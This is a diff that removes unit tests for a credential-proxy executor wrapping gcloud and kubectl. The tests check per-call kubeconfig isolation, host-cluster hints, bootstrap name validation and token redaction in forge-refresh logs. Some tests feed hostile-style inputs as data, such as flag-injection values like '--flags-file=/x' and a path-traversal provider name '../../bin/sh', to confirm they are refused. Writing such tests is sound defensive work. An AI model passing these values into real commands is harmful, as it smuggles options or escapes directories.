-        Each run appends `<KUBECONFIG> <mode or absent> <argv>` to a log, read
-        back by `gcloud_runs`. A help probe and a describe answer the way
-        `fake_gcloud`'s do, so the endpoint decision can run through it.
-        Named `gcloud` in a directory of its own: the executor decides by the
-        executable's name.
-        """
-        stub_dir = Path(self.temp_dir.name) / "logging-gcloud-bin"
-        stub_dir.mkdir(parents=True, exist_ok=True)
-        self.gcloud_log = stub_dir / "runs.log"
-        stub = stub_dir / "gcloud"
-        stub.write_text(
-            textwrap.dedent(
-                f"""\
-                #!/bin/bash
-                mode=$({shlex.quote(sys.executable)} -c 'import os, sys; p = sys.argv[1]; print(oct(os.stat(p).st_mode & 0o777) if os.path.exists(p) else "absent")' "$KUBECONFIG")
-                printf '%s %s %s\\n' "$KUBECONFIG" "$mode" "$*" >> {shlex.quote(str(self.gcloud_log))}
-                case " $* " in
-                    *" --help "*) echo "  --dns-endpoint  Use the DNS endpoint."; exit 0 ;;
-                    *" describe "*) echo "{{}}"; exit 0 ;;
-                esac
-                """
-            )
-            + body
-            + "\n",
-            encoding="utf-8",
-        )
-        stub.chmod(0o755)
-        executor.executables["gcloud"] = str(stub)
-        return executor
-
-    def gcloud_runs(self):
-        """`(kubeconfig, mode, argv)` for each run of `logging_gcloud`."""
-        if not self.gcloud_log.exists():
-            return []
-        return [
-            tuple(line.split(" ", 2))
-            for line in self.gcloud_log.read_text(encoding="utf-8").splitlines()
-        ]
-
-    def assert_own_kubeconfig(self, executor, kubeconfig, mode):
-        self.assertNotEqual(executor.environment["KUBECONFIG"], kubeconfig)
-        self.assertEqual(executor.kubeconfig_dir, Path(kubeconfig).parent)
-        self.assertEqual("0o600", mode)
-        self.assertFalse(Path(kubeconfig).exists(), "the per-call kubeconfig outlived its call")
-
-    def test_plain_gcloud_runs_with_a_kubeconfig_of_its_own(self):
-        executor = self.logging_gcloud(self.executor())
-        result = executor.execute(["gcloud", "auth", "list"])
-        self.assertEqual(0, result.exit_code, result.stderr)
-        runs = self.gcloud_runs()
-        self.assertEqual(1, len(runs))
-        self.assert_own_kubeconfig(executor, runs[0][0], runs[0][1])
-
-    def test_each_gcloud_call_gets_a_different_kubeconfig(self):
-        executor = self.logging_gcloud(self.executor())
-        executor.execute(["gcloud", "auth", "list"])
-        executor.execute(["gcloud", "config", "list"])
-        runs = self.gcloud_runs()
-        self.assertEqual(2, len(runs))
-        self.assertNotEqual(runs[0][0], runs[1][0])
-        for kubeconfig, mode, _ in runs:
-            self.assert_own_kubeconfig(executor, kubeconfig, mode)
-
-    def test_gcloud_kubeconfig_is_removed_after_a_failing_command(self):
-        executor = self.logging_gcloud(self.executor(), body="exit 3")
-        result = executor.execute(["gcloud", "auth", "list"])
-        self.assertEqual(3, result.exit_code)
-        (kubeconfig, mode, _), = self.gcloud_runs()
-        self.assert_own_kubeconfig(executor, kubeconfig, mode)
-
-    def test_gcloud_kubeconfig_is_removed_after_a_timeout(self):
-        executor = self.logging_gcloud(self.executor(timeout_seconds=1), body="sleep 30")
-        result = executor.execute(["gcloud", "auth", "list"])
-        self.assertTrue(result.timed_out)
-        (kubeconfig, mode, _), = self.gcloud_runs()
-        self.assert_own_kubeconfig(executor, kubeconfig, mode)
-
-    def test_gcloud_kubeconfig_is_removed_when_the_spawn_fails(self):
-        executor = self.logging_gcloud(self.executor())
-        with mock.patch.object(credential_proxy.subprocess, "Popen", side_effect=OSError("no such file")):
-            with self.assertRaises(OSError):
-                executor.execute(["gcloud", "auth", "list"])
-        self.assertEqual([], [p for p in executor.kubeconfig_dir.iterdir() if p.name.startswith(".")])
-
-    def test_gcloud_given_a_kubeconfig_still_gets_its_own(self):
-        executor = self.logging_gcloud(self.executor())
-        given = self.seed_managed(executor)
-        executor._execute([executor.executables["gcloud"], "auth", "list"], kubeconfig_path=given)
-        (kubeconfig, mode, _), = self.gcloud_runs()
-        self.assertNotEqual(str(given), kubeconfig)
-        self.assert_own_kubeconfig(executor, kubeconfig, mode)
-
-    def test_gcloud_with_a_forwarded_context_gets_its_own_kubeconfig(self):
-        executor = self.logging_gcloud(self.executor())
-        managed = self.seed_managed(executor)
-        result = executor.execute(["gcloud", "auth", "list"], kubeconfig_context=self.CONTEXT)
-        self.assertEqual(0, result.exit_code, result.stderr)
-        (kubeconfig, mode, _), = self.gcloud_runs()
-        self.assertNotEqual(str(managed), kubeconfig)
-        self.assert_own_kubeconfig(executor, kubeconfig, mode)
-        self.assertTrue(managed.is_file())
-
-    def test_kubectl_still_runs_against_the_base_kubeconfig(self):
-        executor = self.fake_kubectl(self.executor(), body='printf "%s" "$KUBECONFIG"')
-        result = executor.execute(["kubectl", "get", "pods"])
-        self.assertEqual(executor.environment["KUBECONFIG"], result.stdout)
-
-    def test_the_endpoint_describe_runs_with_a_kubeconfig_of_its_own(self):
-        executor = self.logging_gcloud(self.executor())
-        target = credential_proxy_client.ClusterTarget(
-            project="demo-project", location="us-central1", cluster="cluster-a"
-        )
-        executor._endpoint_decision(executor.executables["gcloud"], target)
-        runs = self.gcloud_runs()
-        self.assertTrue(any(" describe " in f" {argv} " for _, _, argv in runs), runs)
-        for kubeconfig, mode, _ in runs:
-            self.assert_own_kubeconfig(executor, kubeconfig, mode)
-        self.assertEqual(len(runs), len({kubeconfig for kubeconfig, _, _ in runs}))
-
-    def test_get_credentials_still_fetches_into_its_pending_file(self):
-        executor = self.logging_gcloud(
-            self.executor(),
-            body=(
-                "printf 'apiVersion: v1\\nkind: Config\\ncurrent-context: %s\\n' "
-                f"{shlex.quote(self.CONTEXT)} > \"$KUBECONFIG\""
-            ),
-        )
-        result = executor.execute(
-            ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-             "--location=us-central1", "--project=demo-project"],
-            wants_kubeconfig=True,
-        )
-        self.assertEqual(0, result.exit_code, result.stderr)
-        self.assertIn(self.CONTEXT, result.kubeconfig)
-        fetches = [run for run in self.gcloud_runs() if "get-credentials" in run[2] and "--help" not in run[2]]
-        self.assertEqual(1, len(fetches))
-        self.assertTrue(Path(fetches[0][0]).name.startswith(".pending-"), fetches)
-        self.assertEqual("absent", fetches[0][1])
-        self.assertTrue((executor.kubeconfig_dir / f"{self.CONTEXT}.yaml").is_file())
-
-    def test_a_confined_gcloud_read_runs_with_a_kubeconfig_of_its_own(self):
-        import task_confinement
-
-        executor = self.logging_gcloud(self.executor())
-        target = credential_proxy_client.ClusterTarget(
-            project="demo-project", location="us-central1", cluster="cluster-a"
-        )
-        confined = task_confinement.confine(["gcloud", "compute", "instances", "list"], None, target)
-        self.assertFalse(confined.isolated)
-        executor.execute(confined.argv, confined=confined)
-        (kubeconfig, mode, _), = self.gcloud_runs()
-        self.assert_own_kubeconfig(executor, kubeconfig, mode)
-
-    def test_bootstrap_prepares_profile_for_later_commands(self):
-        import os
-
-        previous = os.environ.get("GKE_PROJECT_ID")
-        os.environ["GKE_PROJECT_ID"] = "bootstrap-project"
-        try:
-            executor = self.executor()
-            executor.bootstrap(
-                'printf "%s" "$GKE_PROJECT_ID" > "$HOME/bootstrap-state"'
-            )
-        finally:
-            if previous is None:
-                del os.environ["GKE_PROJECT_ID"]
-            else:
-                os.environ["GKE_PROJECT_ID"] = previous
-        self.assertTrue((Path(self.temp_dir.name) / "home" / "bootstrap-state").exists())
-        self.assertEqual(
-            "bootstrap-project",
-            (Path(self.temp_dir.name) / "home" / "bootstrap-state").read_text(),
-        )
-        self.assertNotIn("GKE_PROJECT_ID", executor.environment)
-
-    def test_bootstrap_refuses_a_harness_value_that_is_not_a_gcp_name(self):
-        from unittest import mock
-
-        for name, too_long in (("GKE_PROJECT_ID", "a" * 129), ("GKE_CLUSTER_NAME", "a" * 64), ("GKE_LOCATION", "a" * 64)):
-            for value in ("--flags-file=/x", "-x", "Upper", "a b", "-x:proj", too_long):
-                with self.subTest(name=name, value=value), mock.patch.dict("os.environ", {name: value}):
-                    marker = Path(self.temp_dir.name) / "home" / "ran"
-                    with self.assertRaisesRegex(RuntimeError, f"{name} is not a valid GCP resource name") as raised:
-                        self.executor().bootstrap('touch "$HOME/ran"')
-                    self.assertNotIn(value, str(raised.exception))
-                    self.assertFalse(marker.exists(), "the bootstrap ran past a refused value")
-        with mock.patch.dict(
-            "os.environ",
-            {"GKE_PROJECT_ID": "my-project-1", "GKE_CLUSTER_NAME": "c1", "GKE_LOCATION": "us-central1-a"},
-        ):
-            self.executor().bootstrap('touch "$HOME/ran"')
-        self.assertTrue((Path(self.temp_dir.name) / "home" / "ran").exists())
-        # A domain-scoped project ID is a project ID.
-        with mock.patch.dict("os.environ", {"GKE_PROJECT_ID": "example.com:my-project"}):
-            self.executor().bootstrap("true")
-
-    def test_bootstrap_failure_does_not_return_command_output(self):
-        with self.assertRaisesRegex(RuntimeError, "exit code 9") as raised:
-            self.executor().bootstrap("printf secret >&2; exit 9")
-        self.assertNotIn("secret", str(raised.exception))
-
-    def test_bootstrap_failure_logs_command_output(self):
-        # The exception stays output-free, but an operator reading the sidecar's
-        # own logs needs to see why the bootstrap failed.
-        with self.assertLogs("credential-proxy", level="ERROR") as captured:
-            with self.assertRaisesRegex(RuntimeError, "exit code 9"):
-                self.executor().bootstrap(
-                    "printf came-from-stdout; printf came-from-stderr >&2; exit 9"
-                )
-        logged = "\n".join(captured.output)
-        self.assertIn("came-from-stdout", logged)
-        self.assertIn("came-from-stderr", logged)
-        self.assertIn("exit code 9", logged)
-
-
-# The refusal stop the hint must never trip, loaded from its file: it ships in
-# the agent image, not beside this module.
-_REFUSAL_STOP_PATH = (
-    Path(__file__).resolve().parents[3] / "deploy" / "docker" / "patches" / "permission_refusal_stop.py"
-)
-# What kubectl prints for the reads below.
-_KUBECTL_NOT_FOUND_STDERR = 'Error from server (NotFound): namespaces "seeded-reliability" not found'
-_KUBECTL_NO_RESOURCES_STDERR = "No resources found in seeded-reliability namespace."
-_KUBECTL_EMPTY_JSON_LIST = '{"apiVersion": "v1", "items": [], "kind": "List", "metadata": {"resourceVersion": ""}}'
-_KUBECTL_FOUND_STDOUT = "NAME     READY   STATUS    RESTARTS   AGE\ncheckout-gateway-0   1/1   Running   0   3d\n"
-
-
-class ContextlessKubectlHostHintTest(unittest.TestCase):
-    """A context-less kubectl read that finds nothing says it read the host (#3375)."""
-
-    HOST = "gke_demo-project_us-central1_host-cluster"
-    OTHER = "gke_demo-project_us-central1-a_seeded-a"
-
-    def setUp(self):
-        temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(temp_dir.cleanup)
-        self.temp_dir = Path(temp_dir.name)
-        gke_endpoint.reset_cache()
-        self.addCleanup(gke_endpoint.reset_cache)
-
-    def executor(self, stdout="", stderr="", exit_code=0):
-        """An executor whose kubectl prints `stdout`/`stderr` and exits `exit_code`.
-
-        The pool is off, so no kubeconfig is regenerated; `host_context` is the
-        operator's name for the host, which is what the hint reads.
-        """
-        executor = CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=4096,
-            state_dir=str(self.temp_dir / "state"),
-            scoped_pool=None,
-        )
-        executor.host_context = self.HOST
-        stub_dir = self.temp_dir / "bin"
-        stub_dir.mkdir(exist_ok=True)
-        (stub_dir / "stdout").write_text(stdout, encoding="utf-8")
-        (stub_dir / "stderr").write_text(stderr, encoding="utf-8")
-        stub = stub_dir / "kubectl"
-        stub.write_text(
-            f'#!/bin/bash\ncat "{stub_dir}/stdout"\ncat "{stub_dir}/stderr" >&2\nexit {exit_code}\n',
-            encoding="utf-8",
-        )
-        stub.chmod(0o755)
-        executor.executables["kubectl"] = str(stub)
-        return executor
-
-    def hint_named(self, cluster):
-        return credential_proxy.KUBECTL_HOST_HINT_PREFIX + credential_proxy.KUBECTL_HOST_HINT_NAMED.format(
-            cluster=cluster
-        )
-
-    def test_a_contextless_get_that_is_not_found_names_the_host_cluster(self):
-        executor = self.executor(stderr=_KUBECTL_NOT_FOUND_STDERR, exit_code=1)
-
-        result = executor.execute(["kubectl", "get", "namespace", "seeded-reliability"])
-
-        self.assertIn(self.HOST, result.stderr)
-        self.assertIn("--context <name>", result.stderr)
-        self.assertEqual(1, result.exit_code)
-        self.assertEqual("", result.stdout)
-        self.assertEqual(
-            f"{_KUBECTL_NOT_FOUND_STDERR}\n{self.hint_named(self.HOST)}\n", result.stderr
-        )
-
-    def test_a_contextless_list_with_no_resources_gets_the_line(self):
-        executor = self.executor(stderr=_KUBECTL_NO_RESOURCES_STDERR + "\n")
-
-        result = executor.execute(["kubectl", "get", "pods", "-n", "seeded-reliability"])
-
-        self.assertIn(self.HOST, result.stderr)
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual("", result.stdout)
-        self.assertTrue(result.stderr.startswith(_KUBECTL_NO_RESOURCES_STDERR + "\n"))
-        self.assertTrue(result.stderr.endswith(self.hint_named(self.HOST) + "\n"))
-
-    def test_a_contextless_empty_json_list_keeps_its_stdout_and_gets_the_line(self):
-        executor = self.executor(stdout=_KUBECTL_EMPTY_JSON_LIST)
-
-        result = executor.execute(["kubectl", "get", "pdb", "-A", "-o", "json"])
-
-        self.assertIn(self.HOST, result.stderr)
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual(_KUBECTL_EMPTY_JSON_LIST, result.stdout)
-        self.assertEqual(self.hint_named(self.HOST) + "\n", result.stderr)
-
-    def test_a_contextless_read_that_found_something_is_unchanged(self):
-        executor = self.executor(stdout=_KUBECTL_FOUND_STDOUT, stderr="Warning: something\n")
-
-        result = executor.execute(["kubectl", "get", "pods", "-n", "seeded-reliability"])
-
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual(_KUBECTL_FOUND_STDOUT, result.stdout)
-        self.assertEqual("Warning: something\n", result.stderr)
-
-    def test_a_non_empty_json_list_is_unchanged(self):
-        listed = json.dumps({"kind": "List", "items": [{"kind": "Pod"}]})
-        executor = self.executor(stdout=listed)
-
-        result = executor.execute(["kubectl", "get", "pods", "-o", "json"])
-
-        self.assertEqual(listed, result.stdout)
-        self.assertEqual("", result.stderr)
-
-    def test_a_read_with_context_that_is_not_found_is_unchanged(self):
-        for argv in (
-            ["kubectl", "--context", self.OTHER, "get", "namespace", "seeded-reliability"],
-            ["kubectl", f"--context={self.OTHER}", "get", "namespace", "seeded-reliability"],
-        ):
-            with self.subTest(argv=argv):
-                executor = self.executor(stderr=_KUBECTL_NOT_FOUND_STDERR, exit_code=1)
-                result = executor.execute(argv)
-                self.assertEqual(1, result.exit_code)
-                self.assertEqual(_KUBECTL_NOT_FOUND_STDERR, result.stderr)
-
-    def test_a_read_through_a_forwarded_kubeconfig_is_unchanged(self):
-        # The shim sends KUBECONFIG (or the shell's pin, or a GKE `--context`)
-        # as `kubeconfig_context`; that read named its cluster.
-        executor = self.executor(stderr=_KUBECTL_NOT_FOUND_STDERR, exit_code=1)
-
-        with mock.patch.object(executor, "_resolve_kubeconfig", return_value=None):
-            result = executor.execute(
-                ["kubectl", "get", "namespace", "seeded-reliability"], kubeconfig_context=self.OTHER
-            )
-
-        self.assertEqual(_KUBECTL_NOT_FOUND_STDERR, result.stderr)
-
-    def test_other_empty_list_shapes_get_the_line(self):
-        for stdout in (
-            "apiVersion: v1\nitems: []\nkind: List\nmetadata:\n  resourceVersion: \"\"\n",
-            "[]",
-        ):
-            with self.subTest(stdout=stdout):
-                executor = self.executor(stdout=stdout)
-                result = executor.execute(["kubectl", "get", "pods", "-o", "yaml"])
-                self.assertEqual(stdout, result.stdout)
-                self.assertEqual(self.hint_named(self.HOST) + "\n", result.stderr)
-
-    def test_an_object_with_an_empty_items_field_is_not_an_empty_list(self):
-        for stdout in (
-            json.dumps({"kind": "Widget", "items": []}),
-            "apiVersion: example.com/v1\nitems: []\nkind: Widget\n",
-        ):
-            with self.subTest(stdout=stdout):
-                executor = self.executor(stdout=stdout)
-                result = executor.execute(["kubectl", "get", "widget", "w", "-o", "yaml"])
-                self.assertEqual("", result.stderr)
-
-    def test_a_verb_that_is_not_a_lookup_is_unchanged(self):
-        # api-resources and version print nothing about objects on a cluster.
-        for argv in (
-            ["kubectl", "api-resources", "--api-group=nope"],
-            ["kubectl", "auth", "can-i", "get", "pods"],
-        ):
-            with self.subTest(argv=argv):
-                executor = self.executor()
-                result = executor.execute(argv)
-                self.assertEqual("", result.stderr)
-
-    def test_a_cut_or_timed_out_result_is_unchanged(self):
-        executor = self.executor(stderr=_KUBECTL_NOT_FOUND_STDERR, exit_code=1)
-        for field in ("truncated", "timed_out", "abandoned"):
-            with self.subTest(field=field):
-                came = credential_proxy.ExecutionResult(
-                    exit_code=1, stdout="", stderr=_KUBECTL_NOT_FOUND_STDERR,
-                    duration_ms=1, truncated=False, timed_out=False,
-                )
-                came = replace(came, **{field: True})
-                self.assertIs(came, executor._with_host_hint(["kubectl", "get", "ns", "x"], came))
-
-    def test_an_empty_context_value_names_no_cluster(self):
-        # `--context "$CTX"` with CTX unset: kubectl reads current-context, the host.
-        for argv in (
-            ["kubectl", "--context=", "get", "namespace", "seeded-reliability"],
-            ["kubectl", "--context", "", "get", "namespace", "seeded-reliability"],
-        ):
-            with self.subTest(argv=argv):
-                executor = self.executor(stderr=_KUBECTL_NOT_FOUND_STDERR, exit_code=1)
-                result = executor.execute(argv)
-                self.assertIn(self.hint_named(self.HOST), result.stderr)
-                self.assertEqual(1, result.exit_code)
-
-    def test_a_found_object_whose_kind_ends_in_list_is_not_an_empty_answer(self):
-        # A CRD kind like AllowList with a top-level `items` field of its own.
-        for stdout in (
-            json.dumps({"apiVersion": "example.com/v1", "kind": "AllowList", "items": []}),
-            "apiVersion: example.com/v1\nitems: []\nkind: AllowList\n",
-        ):
-            with self.subTest(stdout=stdout):
-                executor = self.executor(stdout=stdout)
-                result = executor.execute(["kubectl", "get", "allowlist", "default-allow", "-o", "json"])
-                self.assertEqual(stdout, result.stdout)
-                self.assertEqual("", result.stderr)
-
-    def test_a_header_only_custom_columns_read_gets_the_line(self):
-        for flag in (
-            ["-o", "custom-columns=NAME:.metadata.name"],
-            ["-ocustom-columns=NAME:.metadata.name"],
-            ["--output=custom-columns=NAME:.metadata.name"],
-        ):
-            with self.subTest(flag=flag):
-                executor = self.executor(stdout="NAME\n")
-                result = executor.execute(["kubectl", "get", "pods", "-n", "seeded-reliability", *flag])
-                self.assertEqual("NAME\n", result.stdout)
-                self.assertEqual(self.hint_named(self.HOST) + "\n", result.stderr)
-
-    def test_a_custom_columns_read_with_rows_or_a_plain_one_line_read_is_unchanged(self):
-        for argv, stdout in (
-            (["kubectl", "get", "pods", "-o", "custom-columns=NAME:.metadata.name"], "NAME\ncheckout-0\n"),
-            (["kubectl", "get", "pod", "checkout-0", "-o", "name"], "pod/checkout-0\n"),
-        ):
-            with self.subTest(argv=argv):
-                executor = self.executor(stdout=stdout)
-                result = executor.execute(argv)
-                self.assertEqual("", result.stderr)
-
-    def test_a_no_headers_custom_columns_read_with_one_row_is_unchanged(self):
-        # --no-headers drops the header, so one line is a found row (lapis2002 on #3557).
-        for no_headers in (["--no-headers"], ["--no-headers=true"]):
-            with self.subTest(no_headers=no_headers):
-                stdout = "v1.35.8-gke.1\n"
-                executor = self.executor(stdout=stdout)
-                result = executor.execute(
-                    ["kubectl", "get", "node", "x", "-o", "custom-columns=V:.status.nodeInfo.kubeletVersion", *no_headers]
-                )
-                self.assertEqual(stdout, result.stdout)
-                self.assertEqual("", result.stderr)
-
-    def test_a_no_headers_false_custom_columns_read_still_reads_a_lone_header(self):
-        executor = self.executor(stdout="NAME\n")
-        result = executor.execute(
-            ["kubectl", "get", "pods", "-o", "custom-columns=NAME:.metadata.name", "--no-headers=false"]
-        )
-        self.assertEqual(self.hint_named(self.HOST) + "\n", result.stderr)
-
-    def test_a_failure_that_is_not_not_found_is_unchanged(self):
-        stderr = 'error: the server doesn\'t have a resource type "pdbx"'
-        executor = self.executor(stderr=stderr, exit_code=1)
-
-        result = executor.execute(["kubectl", "get", "pdbx"])
-
-        self.assertEqual(stderr, result.stderr)
-
-    def test_without_a_host_name_the_line_still_says_where_it_read(self):
-        executor = self.executor(stderr=_KUBECTL_NOT_FOUND_STDERR, exit_code=1)
-        executor.host_context = ""
-
-        result = executor.execute(["kubectl", "describe", "namespace", "seeded-reliability"])
-
-        self.assertIn(
-            credential_proxy.KUBECTL_HOST_HINT_PREFIX + credential_proxy.KUBECTL_HOST_HINT_UNNAMED,
-            result.stderr,
-        )
-
-    def test_the_line_is_never_read_as_a_refusal_or_a_halt(self):
-        import importlib.util
-
-        spec = importlib.util.spec_from_file_location("permission_refusal_stop", _REFUSAL_STOP_PATH)
-        stop = importlib.util.module_from_spec(spec)
-        spec.loader.exec_module(stop)
-        command = {"command": "kubectl get namespace seeded-reliability"}
-        for hint in (self.hint_named(self.HOST), credential_proxy.KUBECTL_HOST_HINT_PREFIX
-                     + credential_proxy.KUBECTL_HOST_HINT_UNNAMED):
-            for text in (hint, f"{_KUBECTL_NOT_FOUND_STDERR}\n{hint}\n",
-                         json.dumps({"output": f"{_KUBECTL_NOT_FOUND_STDERR}\n{hint}\n", "exit_code": 1})):
-                with self.subTest(text=text):
-                    for failed in (True, False):
-                        self.assertIsNone(stop.classify_refusal(command, text, failed=failed))
-                    self.assertIsNone(stop.definitive_block(text))
-                    for pattern in (stop._POLICY_ACTION_RE, stop._RULE_LINE_RE, stop._VERB_LINE_RE,
-                                    stop._RENDER_LINE_RE, stop._API_DENIED_RE):
-                        self.assertIsNone(pattern.search(text), pattern.pattern)
-            # Nor in the proxy's own refusal vocabulary.
-            for word in ("refus", "denied", "forbidden", "not permitted", "blocked"):
-                self.assertNotIn(word, hint.lower())
-
-
 class GkeContextTest(unittest.TestCase):
     """`parse_gke_context` is the whole trust boundary for kubeconfig content.
 
@@ -9914,1663 +2944,6 @@ class RepositoryValidationTest(unittest.TestCase):
         for value in ("https://[::1/x", "http://[abc]:x/a/b", "https://a]b/c/d"):
             with self.subTest(value=value):
                 self.assertFalse(is_valid_repository(value))
-
-
-class ForgeRefreshExecutorTest(unittest.TestCase):
-    """A failed refresh splits its diagnosis: detail to the log, none to the caller.
-
-    The reply crosses back into the agent sandbox and the caller renders the
-    resulting reason code into a chat room, so it stays output-free. The
-    helper's stderr carries the broker's actual refusal and is the only thing
-    an operator has to read, so it has to reach the sidecar's own log.
-
-    The split lives on the executor rather than on the route because the route
-    is not the only caller: a forge's credential strategy asks for the same
-    operation in-process, and a diagnosis only the HTTP path logged would be
-    absent for exactly the clone that failed.
-    """
-
-    def setUp(self):
-        self.temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(self.temp_dir.cleanup)
-        helpers = Path(self.temp_dir.name)
-        (helpers / "github_token_refresh.py").write_text("#!/usr/bin/env python3\n")
-        patch = mock.patch.object(
-            credential_proxy, "FORGE_REFRESH_HELPER_DIR", str(helpers)
-        )
-        patch.start()
-        self.addCleanup(patch.stop)
-
-    def _refresh(self, result, provider="github"):
-        executor = credential_proxy.CommandExecutor.__new__(
-            credential_proxy.CommandExecutor
-        )
-        executor.execute_internal = lambda argv: result
-        # Reading the managed list needs the gitops-state ConfigMap. Answering
-        # it here keeps these tests about what a failed refresh logs; the gate
-        # itself is tested below.
-        with mock.patch.object(credential_proxy, "repository_is_managed", return_value=True):
-            with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-                with self.assertRaises(RuntimeError) as raised:
-                    executor.refresh_forge_credential(provider, "gke-agentic/infra")
-        return str(raised.exception), logs.output
-
-    @staticmethod
-    def _failure(stderr):
-        return credential_proxy.ExecutionResult(
-            exit_code=1,
-            stdout="",
-            stderr=stderr,
-            duration_ms=5,
-            truncated=False,
-            timed_out=False,
-        )
-
-    def test_logs_broker_refusal_but_keeps_it_out_of_what_it_raises(self):
-        refusal = "Minty returned error (HTTP 403): installation not found"
-        message, logs = self._refresh(self._failure(refusal + "\n"))
-
-        self.assertIn(refusal, "\n".join(logs))
-        self.assertEqual(message, "credential refresh failed")
-
-    def test_truncates_oversized_stderr(self):
-        # `_execute` bounds output at CREDENTIAL_PROXY_MAX_OUTPUT_BYTES, 4 MiB by
-        # default, which is not a log line -- and this path runs on every failed
-        # cron tick.
-        # The tail: the helper names the failure on its last line, after the
-        # steps that ran before it.
-        _, logs = self._refresh(self._failure("x" * 5000 + "FATAL: why"))
-
-        detail = logs[0].split("github credential refresh exited 1: ", 1)[1]
-        self.assertEqual(1000, len(detail))
-        self.assertTrue(detail.endswith("FATAL: why"))
-
-    def test_omits_the_detail_when_stderr_is_empty(self):
-        _, logs = self._refresh(self._failure("   \n"))
-
-        self.assertTrue(logs[0].endswith("github credential refresh exited 1"))
-
-    def test_a_successful_refresh_logs_what_the_helper_said_at_info(self):
-        # The helper names the branch that minted the identity token and how
-        # long it took; a refresh that fell through to gcloud and still
-        # succeeded is visible only from this line.
-        said = (
-            "[SRE-AUTH] WARNING: no identity token from the metadata server (HTTP Error 404: Not Found after 0.01s); asking gcloud.\n"
-            "[SRE-AUTH] Minted the broker OIDC token through gcloud in 1.20s.\n"
-            "[SRE-AUTH] GitHub authentication successfully configured for repository: gke-agentic/infra\n"
-        )
-        executor = credential_proxy.CommandExecutor.__new__(credential_proxy.CommandExecutor)
-        executor.execute_internal = lambda argv: credential_proxy.ExecutionResult(
-            exit_code=0, stdout="", stderr=said, duration_ms=5, truncated=False, timed_out=False
-        )
-        with mock.patch.object(credential_proxy, "repository_is_managed", return_value=True):
-            with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                executor.refresh_forge_credential("github", "gke-agentic/infra")
-        line = [entry for entry in logs.output if "github credential refresh: " in entry]
-        self.assertEqual(1, len(line), logs.output)
-        self.assertIn("asking gcloud", line[0])
-        self.assertIn("through gcloud in 1.20s", line[0])
-        self.assertTrue(line[0].startswith("INFO:"))
-
-    def test_a_successful_read_only_mint_logs_nothing(self):
-        # One per clone of a context repository; only the refresh asks for the
-        # success line.
-        executor = credential_proxy.CommandExecutor.__new__(credential_proxy.CommandExecutor)
-        executor.execute_internal = lambda argv: credential_proxy.ExecutionResult(
-            exit_code=0, stdout="ghs_token", stderr="[SRE-AUTH] Minted a read-only installation token for repository: o/r\n", duration_ms=5, truncated=False, timed_out=False
-        )
-        with self.assertNoLogs(credential_proxy.LOGGER, level="INFO"):
-            executor._run_forge_helper("github", Path(__file__), ["o/r", "--read-only"], "read-only credential mint")
-
-    def test_redacts_token_shapes_out_of_the_detail(self):
-        token = "ghs_" + "A" * 36
-        _, logs = self._refresh(self._failure(f"HTTP 403 echoed {token} back"))
-
-        self.assertNotIn(token, logs[0])
-        self.assertIn("[REDACTED]", logs[0])
-
-    def test_redacts_before_truncating(self):
-        # Truncating first would slice a token in half and leave the prefix in
-        # the log, where the shape no longer matches.
-        token = "ghs_" + "B" * 36
-        _, logs = self._refresh(self._failure("y" * 990 + token))
-
-        self.assertNotIn("ghs_", logs[0])
-        self.assertNotIn("B" * 20, logs[0])
-
-    def test_an_unmanaged_repository_never_reaches_the_helper(self):
-        executor = credential_proxy.CommandExecutor.__new__(
-            credential_proxy.CommandExecutor
-        )
-        calls = []
-        executor.execute_internal = lambda argv: calls.append(argv)
-        with mock.patch.object(
-            credential_proxy, "repository_is_managed", return_value=False
-        ):
-            with self.assertRaises(PermissionError):
-                executor.refresh_forge_credential("github", "someone-else/infra")
-        self.assertEqual(calls, [])
-
-    def test_a_provider_name_cannot_reach_out_of_the_helper_directory(self):
-        # The provider comes from a forge class today rather than from a
-        # request. The grammar is what keeps that true if a route ever passes
-        # one through.
-        executor = credential_proxy.CommandExecutor.__new__(
-            credential_proxy.CommandExecutor
-        )
-        executor.execute_internal = lambda argv: self.fail("helper was run")
-        for provider in ("../../bin/sh", "git hub", "", "GitHub", "a" * 40):
-            with self.subTest(provider=provider):
-                with self.assertRaises(ValueError):
-                    executor.refresh_forge_credential(provider, "gke-agentic/infra")
-
-    def test_an_absent_helper_is_a_refusal_not_a_no_op(self):
-        # A strategy told its credential was made current, when it was not, is
-        # a 401 later from inside a clone that reads like a missing repository.
-        executor = credential_proxy.CommandExecutor.__new__(
-            credential_proxy.CommandExecutor
-        )
-        executor.execute_internal = lambda argv: self.fail("helper was run")
-        brokered = mock.Mock(credential=providers.BrokeredCredential("gitlab", None), hosts=("gitlab.com",))
-        with mock.patch.object(credential_proxy, "repository_is_managed", return_value=True), \
-                mock.patch.object(credential_proxy, "_provider_forge", return_value=brokered):
-            with self.assertRaises(RuntimeError) as raised:
-                executor.refresh_forge_credential("gitlab", "gke-agentic/infra")
-        self.assertIn("gitlab", str(raised.exception))
-
-    def test_serializes_concurrent_refreshes_and_coalesces_second_caller(self):
-        executor = credential_proxy.CommandExecutor.__new__(
-            credential_proxy.CommandExecutor
-        )
-        calls = []
-        started_event = threading.Event()
-
-        def slow_execute(argv, cwd=None):
-            calls.append(list(argv))
-            started_event.set()
-            time.sleep(0.05)
-            return credential_proxy.ExecutionResult(
-                exit_code=0,
-                stdout="",
-                stderr="",
-                duration_ms=50,
-                truncated=False,
-                timed_out=False,
-            )
-
-        executor.execute_internal = slow_execute
-        results = []
-
-        def worker():
-            try:
-                executor.refresh_forge_credential("github", "gke-agentic/infra")
-                results.append("ok")
-            except Exception as e:
-                results.append(e)
-
-        with mock.patch.object(credential_proxy, "repository_is_managed", return_value=True):
-            t1 = threading.Thread(target=worker)
-            t2 = threading.Thread(target=worker)
-            t1.start()
-            started_event.wait(timeout=1.0)
-            t2.start()
-            t1.join(timeout=2.0)
-            t2.join(timeout=2.0)
-
-        self.assertEqual(results, ["ok", "ok"])
-        # Only one helper execution occurred because the second caller coalesced.
-        self.assertEqual(len(calls), 1)
-
-    def test_serializes_concurrent_refreshes_and_fails_queued_waiter_without_rerunning(self):
-        executor = credential_proxy.CommandExecutor.__new__(
-            credential_proxy.CommandExecutor
-        )
-        calls = []
-        started_event = threading.Event()
